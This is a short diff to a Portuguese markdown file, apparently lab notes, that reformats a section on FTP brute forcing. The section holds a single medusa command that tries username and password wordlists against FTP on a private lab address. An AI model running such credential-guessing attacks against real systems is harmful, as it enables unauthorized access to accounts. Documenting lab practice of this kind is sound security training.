@@ -1,6 +1,6 @@
-```
 
 ### 2. Força Bruta em FTP (`-M ftp`)
+
 ```bash
 medusa -h 192.168.56.102 -U users.txt -P pass.txt -M ftp -t 4
 ```
